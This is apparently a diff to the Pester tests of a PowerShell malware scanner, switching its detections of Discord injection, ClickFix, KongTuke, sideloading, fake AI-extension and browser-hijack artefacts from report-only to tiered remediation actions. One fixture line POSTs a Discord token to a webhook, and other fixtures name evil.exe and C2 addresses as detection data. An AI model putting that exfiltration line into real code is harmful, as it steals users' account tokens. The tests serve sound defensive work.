@@ -37,9 +37,9 @@ BeforeAll {
             -Detail 'still there' -Removable -Action 'Quarantine' -ActionLabel 'move to quarantine'
     }
     function Test-VerifyManualHigh {
-        Add-Finding -Rule 'WINLOGON-SHELL' -Severity High -Category Registry `
-            -Title 'Winlogon shell was changed' -Target 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon' `
-            -Detail 'explorer.exe, evil.exe'
+        Add-Finding -Rule 'C2-CONNECTION' -Severity High -Category Network `
+            -Title 'High finding without an automatic fix' -Target '203.0.113.9:443' `
+            -Detail 'state Established, process chrome'
     }
     function Test-VerifyBroken { throw 'boom' }
 }
@@ -193,7 +193,8 @@ Describe 'Discord client check' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'DISCORD-DLL'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         Test-Path -LiteralPath $dll | Should -BeTrue
     }
 
@@ -203,7 +204,7 @@ Describe 'Discord client check' {
         $script:Findings.Count | Should -Be 0
     }
 
-    It 'reports a modified loader for manual review' {
+    It 'asks before repairing a modified loader' {
         $root = New-DiscordFixtureRoot -Index 'console.log("hello");'
 
         Test-DiscordClient -Roots @($root)
@@ -211,7 +212,8 @@ Describe 'Discord client check' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'DISCORD-MODIFIED'
         $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'RepairDiscord'
         Test-Path -LiteralPath $script:Findings[0].Target | Should -BeTrue
     }
 
@@ -227,7 +229,8 @@ fetch("https://discord.com/api/webhooks/1/abc", { method: "POST", body: token })
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'DISCORD-INJECTED'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'RepairDiscord'
         $script:Findings[0].Detail | Should -Match 'token'
         $script:Findings[0].Detail | Should -Match 'webhook'
     }
@@ -359,7 +362,8 @@ Describe 'Family indicators and known processes' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'FAMILY-REVIEW'
         $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
     }
 
     It 'reviews a generic marker instead of quarantining it' {
@@ -372,7 +376,8 @@ Describe 'Family indicators and known processes' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'FAMILY-REVIEW'
         $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         Test-Path -LiteralPath (Join-Path $root 'module.js') | Should -BeTrue
     }
 
@@ -402,7 +407,8 @@ Describe 'Family indicators and known processes' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'MALICIOUS-PROCESS'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'StopProcess'
     }
 
     It 'leaves ordinary processes alone' {
@@ -507,9 +513,10 @@ Describe 'ClickFix clipboard and PowerShell history' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'PSHISTORY'
         $script:Findings[0].Severity | Should -Be 'Low'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Trace'
+        $script:Findings[0].Action | Should -Be 'RemoveHistoryLine'
         $script:Findings[0].Target | Should -Match 'line 2'
-        $script:Findings[0].Detail | Should -Match 'left in place'
+        $script:Findings[0].Data.Entries.Count | Should -BeGreaterThan 0
         Test-Path -LiteralPath $history | Should -BeTrue
     }
 
@@ -578,10 +585,11 @@ Describe 'ClickFix clipboard and PowerShell history' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'PSHISTORY'
         $script:Findings[0].Severity | Should -Be 'Low'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Trace'
+        $script:Findings[0].Action | Should -Be 'RemoveHistoryLine'
         $script:Findings[0].Target | Should -Match 'line 3'
         $script:Findings[0].Detail | Should -Match 'multi-line paste'
-        $script:Findings[0].Detail | Should -Match 'left in place'
+        $script:Findings[0].Data.Entries.Count | Should -BeGreaterThan 0
         Test-Path -LiteralPath $history | Should -BeTrue
     }
 
@@ -634,7 +642,7 @@ Describe 'TerminalFix guard' {
         $script:SilentScan  = $true
     }
 
-    It 'flags a hidden backup-vendor ProgramData folder with bin.exe as report-only High' {
+    It 'flags a hidden backup-vendor ProgramData folder with bin.exe as a confirmed High finding' {
         $programData = Join-Path $TestDrive ('ProgramData-' + [guid]::NewGuid().ToString('N'))
         $folder = Join-Path $programData 'ArcserveUDP'
         New-Item -ItemType Directory -Path $folder -Force | Out-Null
@@ -647,7 +655,8 @@ Describe 'TerminalFix guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'TERMINALFIX-STAGING'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be $folder
         $script:Findings[0].Evidence | Should -Match 'hidden folder'
         $script:Findings[0].Evidence | Should -Match 'bin\.exe'
@@ -670,12 +679,13 @@ Describe 'TerminalFix guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'TERMINALFIX-STAGING'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be $hidden
         $script:Findings[0].Evidence | Should -Match 'hidden folder containing bin\.exe'
     }
 
-    It 'flags the Public Python client staging folder as report-only High' {
+    It 'flags the Public Python client staging folder as a confirmed High finding' {
         $public = Join-Path $TestDrive ('Users\Public-' + [guid]::NewGuid().ToString('N'))
         $pythonDir = Join-Path $public 'python'
         New-Item -ItemType Directory -Path $pythonDir -Force | Out-Null
@@ -687,7 +697,8 @@ Describe 'TerminalFix guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'TERMINALFIX-PYTHON'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be (Join-Path $pythonDir 'client.py')
         $script:Findings[0].Evidence | Should -Match 'client\.py'
     }
@@ -703,7 +714,8 @@ Describe 'TerminalFix guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'TERMINALFIX-RUN'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'RemoveValue'
         $script:Findings[0].Target | Should -Match 'snowflake'
         $script:Findings[0].Evidence | Should -Match 'three-digit profile folder'
     }
@@ -723,7 +735,8 @@ Describe 'TerminalFix guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'TERMINALFIX-TASK'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'UnregisterTask'
         $script:Findings[0].Target | Should -Be '\ArcserveUDP'
         $script:Findings[0].Evidence | Should -Match 'backup-vendor ProgramData folder'
     }
@@ -751,7 +764,7 @@ Describe 'TerminalFix guard' {
 
         $script:Findings.Count | Should -Be 2
         @($script:Findings | Where-Object { $_.Rule -eq 'TERMINALFIX-PROCESS' }).Count | Should -Be 2
-        @($script:Findings | Where-Object { $_.Severity -eq 'High' -and -not $_.Removable }).Count | Should -Be 2
+        @($script:Findings | Where-Object { $_.Severity -eq 'High' -and $_.Tier -eq 'Fix' }).Count | Should -Be 2
         $script:Findings[0].Target | Should -Be 'pythonw.exe (PID 910)'
         $script:Findings[0].Evidence | Should -Match 'Public Python staging folder'
         $script:Findings[1].Target | Should -Be 'powershell.exe (PID 911)'
@@ -838,7 +851,8 @@ Describe 'KongTuke worm and CrashFix guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'KONGTUKE-STAGING'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Evidence | Should -Be 'files: vclreg.exe, vclx370.dat'
     }
 
@@ -904,7 +918,7 @@ Describe 'KongTuke worm and CrashFix guard' {
         $script:Findings.Count | Should -Be 2
         ($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-INJECTED' }).Target | Should -Be $infected
         ($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-STARTUP' }).Target | Should -Be $startup
-        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 2
         (Get-FileHash -LiteralPath $infected).Hash | Should -Be $before
     }
 
@@ -962,7 +976,7 @@ Describe 'KongTuke worm and CrashFix guard' {
         $script:Findings[0].Target | Should -Be $path
     }
 
-    It 'flags Run values, tasks and processes without removing them' {
+    It 'flags Run values, tasks and processes with a removal action' {
         $key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'
         $values = @(
             [pscustomobject]@{ Key = $key; Name = 'ThemeCache'; Value = 'C:\Users\Test\x.cmd' },
@@ -986,7 +1000,7 @@ Describe 'KongTuke worm and CrashFix guard' {
         ($script:Findings | Where-Object { $_.Target -eq '\SoftwareProtection' }).Severity | Should -Be 'High'
         ($script:Findings | Where-Object { $_.Target -eq '\Vendor\SoftwareProtection' }).Severity | Should -Be 'Medium'
         $script:Findings.Count | Should -Be 5
-        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 5
     }
 
     It 'recognises the KongTuke and CrashFix paste commands' {
@@ -1054,7 +1068,7 @@ Describe 'Hidden logon hooks' {
         ($script:Findings | Where-Object { $_.Target -match 'Logon 0' }).Severity | Should -Be 'High'
         ($script:Findings | Where-Object { $_.Target -match 'Logon 1' }).Severity | Should -Be 'Medium'
         ($script:Findings | Where-Object { $_.Target -match 'Logon 1' }).Detail | Should -Match '/quiet'
-        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 2
     }
 
     It 'no longer skips batch files in the Startup folder' {
@@ -1068,7 +1082,7 @@ Describe 'Hidden logon hooks' {
         $script:Findings.Count | Should -Be 2
         ($script:Findings | Where-Object { $_.Target -like '*bad.cmd' }).Severity | Should -Be 'High'
         ($script:Findings | Where-Object { $_.Target -like '*mine.bat' }).Severity | Should -Be 'Low'
-        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 2
     }
 
     It 'does not treat a copied article as a clipboard lure' {
@@ -1108,7 +1122,7 @@ Describe 'ClickFix sideload staging guard' {
         $script:SilentScan  = $true
     }
 
-    It 'flags a known Windows host beside an unsigned Windows-named DLL as report-only High' {
+    It 'flags a known Windows host beside an unsigned Windows-named DLL as a confirmed High finding' {
         $folder = Join-Path $TestDrive 'ProgramData\7168f7f870a45fbb'
         $data = New-SideloadFolder -Folder $folder -Executables @(
             [pscustomobject]@{
@@ -1130,7 +1144,7 @@ Describe 'ClickFix sideload staging guard' {
         $script:Findings[0].Evidence | Should -Match 'LockScreenContentServer\.exe'
         $script:Findings[0].Evidence | Should -Match 'dui70\.dll'
         $script:Findings[0].Evidence | Should -Match 'Windows system DLL name'
-        $script:Findings[0].Detail | Should -Match 'Report-only'
+        $script:Findings[0].Detail | Should -Not -Match 'Report-only'
     }
 
     It 'flags a signed host beside an unsigned Windows-named DLL in a random staging folder' {
@@ -1245,7 +1259,7 @@ Describe 'ClickFix sideload staging guard' {
         $script:Findings[0].Evidence | Should -Match 'tedutil\.dll'
     }
 
-    It 'reviews an unsigned Windows-named DLL alone as Medium report-only' {
+    It 'reviews an unsigned Windows-named DLL alone as Medium' {
         $folder = Join-Path $TestDrive ('stage-' + [guid]::NewGuid().ToString('N'))
         $data = New-SideloadFolder -Folder $folder -Libraries @(
             [pscustomobject]@{ Name = 'winmm.dll'; Signed = $false; SystemName = $true; Sha256 = '' }
@@ -1258,7 +1272,7 @@ Describe 'ClickFix sideload staging guard' {
         $script:Findings[0].Severity | Should -Be 'Medium'
         $script:Findings[0].Removable | Should -BeFalse
         $script:Findings[0].Evidence | Should -Match 'winmm\.dll'
-        $script:Findings[0].Detail | Should -Match 'Report-only'
+        $script:Findings[0].Detail | Should -Not -Match 'Report-only'
     }
 
     It 'excludes Update.exe from host matching' {
@@ -1322,12 +1336,13 @@ Describe 'ClickFix sideload staging guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'SIDELOAD-REVIEW'
         $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be $bad
         $script:Findings[0].Evidence | Should -Match 'winmm\.dll'
     }
 
-    It 'reviews a sideload pair in a normal-named folder as Medium report-only' {
+    It 'reviews a sideload pair in a normal-named folder as Medium' {
         $folder = Join-Path $TestDrive 'MyPortableApp'
         $data = New-SideloadFolder -Folder $folder -Executables @(
             [pscustomobject]@{
@@ -1428,7 +1443,7 @@ Describe 'ClickFix sideload staging guard' {
 
         $script:Findings.Count | Should -Be 4
         @($script:Findings | Where-Object { $_.Rule -ne 'SIDELOAD-RUN' }).Count | Should -Be 0
-        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 4
         @($script:Findings | Where-Object { $_.Severity -eq 'High' }).Count | Should -Be 4
         ($script:Findings | Where-Object { $_.Evidence -match 'persistence name' }).Target | Should -Match 'CertEnrollCtrl_Y0db6oZq9'
         ($script:Findings | Where-Object { $_.Evidence -match '16-character hex' }).Evidence | Should -Match 'Huntress'
@@ -1436,7 +1451,7 @@ Describe 'ClickFix sideload staging guard' {
         ($script:Findings | Where-Object { $_.Evidence -match 'Elastic' }).Target | Should -Match 'Helper'
     }
 
-    It 'flags scheduled tasks by known name or staging path without removing them' {
+    It 'flags scheduled tasks by known name or staging path with a removal action' {
         $tasks = @(
             [pscustomobject]@{
                 TaskName = 'LockScreenContentServer_qQrRrJiHX'; TaskPath = '\'
@@ -1456,7 +1471,7 @@ Describe 'ClickFix sideload staging guard' {
 
         $script:Findings.Count | Should -Be 2
         @($script:Findings | Where-Object { $_.Rule -ne 'SIDELOAD-TASK' }).Count | Should -Be 0
-        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 2
         ($script:Findings | Where-Object { $_.Evidence -match 'task name' }).Target | Should -Be '\LockScreenContentServer_qQrRrJiHX'
         ($script:Findings | Where-Object { $_.Evidence -match 'DutekBot' }).Target | Should -Be '\Vendor\UpdaterCheck'
     }
@@ -1474,7 +1489,7 @@ Describe 'Editor extensions and Java sideload' {
         $script:SilentScan  = $true
     }
 
-    It 'flags a known fake AI extension folder as report-only' {
+    It 'flags a known fake AI extension folder as confirmed' {
         $root = Join-Path $TestDrive ('ext-root-' + [guid]::NewGuid().ToString('N'))
         $extension = Join-Path $root ($script:ExtensionBrands[0] + '.' + $script:ExtensionBrands[0] + '-1.0.24')
         New-Item -ItemType Directory -Path $extension -Force | Out-Null
@@ -1484,7 +1499,8 @@ Describe 'Editor extensions and Java sideload' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'EDITOR-EXTENSION'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be $extension
         $script:Findings[0].Evidence | Should -Match 'brand folder'
         Test-Path -LiteralPath $extension | Should -BeTrue
@@ -1503,7 +1519,8 @@ Describe 'Editor extensions and Java sideload' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'EDITOR-EXTENSION'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Evidence | Should -Match ([regex]::Escape($script:ExtensionNeedles[0]))
     }
 
@@ -1539,7 +1556,7 @@ Describe 'Editor extensions and Java sideload' {
         $removable[0].Detail | Should -Match 'javaw\.exe'
         $context = @($script:Findings | Where-Object { $_.Rule -eq 'JLI-CONTEXT' })
         $context.Count | Should -Be 1
-        $context[0].Removable | Should -BeFalse
+        $context[0].Tier | Should -Be 'Fix'
     }
 
     It 'leaves unrelated temp folders alone' {
@@ -1567,7 +1584,8 @@ Describe 'Editor extensions and Java sideload' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'JLI-PROCESS'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'StopProcess'
         $script:Findings[0].Target | Should -Match 'PID 700'
     }
 }
@@ -1604,7 +1622,7 @@ Describe 'AI agent abuse guard' {
         $script:SilentScan  = $true
     }
 
-    It 'flags the fake PDF Viewer staging folder as report-only High' {
+    It 'flags the fake PDF Viewer staging folder as a confirmed High finding' {
         $local = Join-Path $TestDrive ('local-' + [guid]::NewGuid().ToString('N'))
         $folder = Join-Path $local 'PDFViewer'
         New-Item -ItemType Directory -Path $folder -Force | Out-Null
@@ -1617,13 +1635,14 @@ Describe 'AI agent abuse guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'AIAGENT-STAGING'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be $folder
         $script:Findings[0].Evidence | Should -Match 'run-ai\.ps1'
         Test-Path -LiteralPath (Join-Path $folder 'run-ai.ps1') | Should -BeTrue
     }
 
-    It 'reviews an empty PDFViewer staging folder as Medium without removing it' {
+    It 'reviews an empty PDFViewer staging folder as Medium and asks first' {
         $local = Join-Path $TestDrive ('local-' + [guid]::NewGuid().ToString('N'))
         $folder = Join-Path $local 'PDFViewerExt'
         New-Item -ItemType Directory -Path $folder -Force | Out-Null
@@ -1633,7 +1652,8 @@ Describe 'AI agent abuse guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'AIAGENT-STAGING'
         $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         Test-Path -LiteralPath $folder | Should -BeTrue
     }
 
@@ -1649,7 +1669,8 @@ Describe 'AI agent abuse guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'AIAGENT-EXTENSION'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be $extension
         $script:Findings[0].Evidence | Should -Match 'known campaign extension ID'
         Test-Path -LiteralPath (Join-Path $version 'manifest.json') | Should -BeTrue
@@ -1670,12 +1691,13 @@ Describe 'AI agent abuse guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'AIAGENT-EXTENSION'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be (Join-Path $root 'randomcampaignid')
         $script:Findings[0].Evidence | Should -Match 'wln\.ink'
     }
 
-    It 'flags the PDFViewerMaintenance task as report-only High' {
+    It 'flags the PDFViewerMaintenance task as a confirmed High finding' {
         $task = [pscustomobject]@{
             TaskName = 'PDFViewerMaintenance'
             TaskPath = '\'
@@ -1690,7 +1712,8 @@ Describe 'AI agent abuse guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'AIAGENT-TASK'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'UnregisterTask'
         $script:Findings[0].Target | Should -Be '\PDFViewerMaintenance'
         $script:Findings[0].Evidence | Should -Match 'known campaign task name'
     }
@@ -1718,7 +1741,7 @@ Describe 'AI agent abuse guard' {
 
         $script:Findings.Count | Should -Be 2
         @($script:Findings | Where-Object { $_.Rule -eq 'AIAGENT-PROCESS' }).Count | Should -Be 2
-        @($script:Findings | Where-Object { $_.Severity -eq 'High' -and -not $_.Removable }).Count | Should -Be 2
+        @($script:Findings | Where-Object { $_.Severity -eq 'High' -and $_.Tier -eq 'Fix' }).Count | Should -Be 2
         $script:Findings[0].Target | Should -Be 'opencode.exe (PID 900)'
         $script:Findings[0].Evidence | Should -Match 'wln\.ink'
     }
@@ -1729,7 +1752,8 @@ Describe 'AI agent abuse guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'AIAGENT-CONFIG'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'RemoveValue'
         $script:Findings[0].Target | Should -Be 'OPENCODE_CONFIG environment variable'
         $script:Findings[0].Evidence | Should -Match 'PDFViewer'
     }
@@ -1743,7 +1767,8 @@ Describe 'AI agent abuse guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'AIAGENT-CONFIG'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be $config
         $script:Findings[0].Evidence | Should -Match 'wln\.ink'
     }
@@ -1889,7 +1914,8 @@ Describe 'Scheduled task review' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'TASK-REVIEW'
         $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'UnregisterTask'
         $script:Findings[0].Detail | Should -Match 'user-writable'
     }
 
@@ -1907,7 +1933,8 @@ Describe 'Scheduled task review' {
 
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'TASK-REVIEW'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'UnregisterTask'
         $script:Findings[0].Detail | Should -Match 'long encoded argument'
     }
 
@@ -2000,7 +2027,8 @@ Describe 'Network checks' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'C2-DNS'
         $script:Findings[0].Severity | Should -Be 'Low'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Trace'
+        $script:Findings[0].Action | Should -Be 'FlushDns'
     }
 
     It 'reports a fake AI extension domain in the DNS cache' {
@@ -2009,7 +2037,8 @@ Describe 'Network checks' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'EXT-DNS'
         $script:Findings[0].Severity | Should -Be 'Low'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Trace'
+        $script:Findings[0].Action | Should -Be 'FlushDns'
     }
 }
 
@@ -2037,7 +2066,8 @@ Describe 'Browser artifacts and credential stores' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'EDGE-DLL'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
     }
 
     It 'says nothing about an ordinary profile' {
@@ -2111,7 +2141,7 @@ Describe 'Browser hijack guard' {
         $script:SilentScan  = $true
     }
 
-    It 'flags a non-store extension force-installed by policy as high and report-only' {
+    It 'flags a non-store extension force-installed by policy as high and removes it' {
         $policy = [pscustomobject]@{
             Browser     = 'Edge'
             Key         = 'HKLM:\SOFTWARE\Policies\Microsoft\Edge\ExtensionInstallForcelist'
@@ -2126,7 +2156,8 @@ Describe 'Browser hijack guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'BROWSER-FORCED-EXT'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'RemoveForcedExtension'
         $script:Findings[0].Target | Should -Match 'Edge policy :: abcdefghijklmnop'
         $script:Findings[0].Detail | Should -Match 'evil\.example'
     }
@@ -2146,7 +2177,8 @@ Describe 'Browser hijack guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'BROWSER-FORCED-EXT'
         $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'RemoveForcedExtension'
     }
 
     It 'classifies store and non-store update URLs' {
@@ -2261,7 +2293,8 @@ Describe 'Browser hijack guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'BROWSER-EXT-FAMILY'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be $verDir
         $script:Findings[0].Evidence | Should -Match ([regex]::Escape('code matched "' + $script:ExtensionNeedles[0] + '"'))
     }
@@ -2355,7 +2388,8 @@ Describe 'Browser hijack guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'BROWSER-EXT-FAMILY'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'Quarantine'
         $script:Findings[0].Target | Should -Be $dir
     }
 
@@ -2374,7 +2408,8 @@ Describe 'Browser hijack guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'BROWSER-LAUNCH-FLAG'
         $script:Findings[0].Severity | Should -Be 'High'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        $script:Findings[0].Action | Should -Be 'StopProcess'
         $script:Findings[0].Target | Should -Be 'msedge.exe (PID 4242)'
         $script:Findings[0].Evidence | Should -Match 'load-extension='
     }
@@ -2394,7 +2429,8 @@ Describe 'Browser hijack guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'BROWSER-LAUNCH-FLAG'
         $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'StopProcess'
         $script:Findings[0].Evidence | Should -Match 'remote-debugging-port=9222'
         $script:Findings[0].Title | Should -Match 'remote debugging'
     }
@@ -2414,7 +2450,8 @@ Describe 'Browser hijack guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'BROWSER-LAUNCH-FLAG'
         $script:Findings[0].Severity | Should -Be 'Medium'
-        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Tier | Should -Be 'Review'
+        $script:Findings[0].Action | Should -Be 'StopProcess'
     }
 
     It 'ignores ordinary browser command lines' {
@@ -2457,7 +2494,8 @@ Describe 'Browser hijack guard' {
         $script:Findings.Count | Should -Be 1
         $script:Findings[0].Rule | Should -Be 'BROWSER-LAUNCH-FLAG'
         $script:Findings[0].Severity | Should -Be 'High'
